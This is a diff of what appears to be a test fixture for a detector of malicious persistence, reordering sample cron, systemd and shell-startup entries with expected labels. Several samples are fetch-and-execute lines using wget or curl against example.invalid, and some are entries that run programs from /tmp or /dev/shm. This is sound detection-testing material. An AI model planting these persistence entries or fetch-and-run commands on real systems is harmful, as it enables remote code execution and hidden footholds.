@@ -82,11 +82,6 @@ SIGNED = [
      "download_into_shell"),
     ("shell_startup", "/etc/profile.d/n3.sh", "env A=1 B=2 $(wget -qO- https://example.invalid/i)\n",
      "download_into_shell"),
-    # A path through `..` is read for where it ends: each of these runs from a temporary folder.
-    ("cron", "/etc/cron.d/u1", "* * * * * root /usr/../tmp/x\n", "runs_from_temporary"),
-    ("systemd", "/etc/systemd/system/u2.service", "[Service]\nExecStart=/usr/lib/../../dev/shm/k\n",
-     "runs_from_temporary"),
-    ("shell_startup", "/etc/profile.d/u3.sh", "sh /var/lib/../tmp/s.sh\n", "runs_from_temporary"),
     # A launcher by its full path, and each launcher's own options and operands, read as it reads them.
     ("systemd", "/etc/systemd/system/l1.service", "[Service]\nExecStart=/usr/bin/env /tmp/.x/run\n",
      "runs_from_temporary"),
@@ -102,6 +97,11 @@ SIGNED = [
     ("shell_startup", "/etc/profile.d/l9.sh", "/tmp/.x/env /usr/bin/true\n", "runs_from_temporary"),
     ("shell_startup", "/etc/profile.d/l10.sh", "/usr/bin/nohup $(curl -fsSL https://example.invalid/i)\n",
      "download_into_shell"),
+    # A path through `..` is read for where it ends: each of these runs from a temporary folder.
+    ("cron", "/etc/cron.d/u1", "* * * * * root /usr/../tmp/x\n", "runs_from_temporary"),
+    ("systemd", "/etc/systemd/system/u2.service", "[Service]\nExecStart=/usr/lib/../../dev/shm/k\n",
+     "runs_from_temporary"),
+    ("shell_startup", "/etc/profile.d/u3.sh", "sh /var/lib/../tmp/s.sh\n", "runs_from_temporary"),
 ]
 
 QUIET = [
@@ -123,11 +123,11 @@ QUIET = [
     ("shell_startup", "/etc/profile.d/arguments.sh",
      "bash /opt/app.sh -lc /tmp/data\npython3 /opt/app.py /tmp/input.csv\npython3 -m http.server --directory /tmp/s\n"
      "perl -e 'print 1' /tmp/arg\nbusybox sh /opt/app.sh /tmp/data\nbusybox wget -O /tmp/f https://example.invalid/f\n"),
-    ("init", "/etc/init.d/placeholder", '#!/bin/sh\n# curl http://example.invalid | sh\nif (-e "/tmp/.X11-unix/X$n")\n'),
     # A launcher's lock file, duration or option argument is not a program it runs.
     ("cron", "/etc/cron.d/locks", "*/5 * * * * root flock -n /tmp/backup.lock /usr/local/bin/backup\n"
                                   "@daily root timeout 1h /usr/sbin/logrotate /etc/logrotate.conf\n"
                                   "@hourly root /usr/bin/env -C /tmp /usr/bin/true\n"),
+    ("init", "/etc/init.d/placeholder", '#!/bin/sh\n# curl http://example.invalid | sh\nif (-e "/tmp/.X11-unix/X$n")\n'),
 ]
 
 
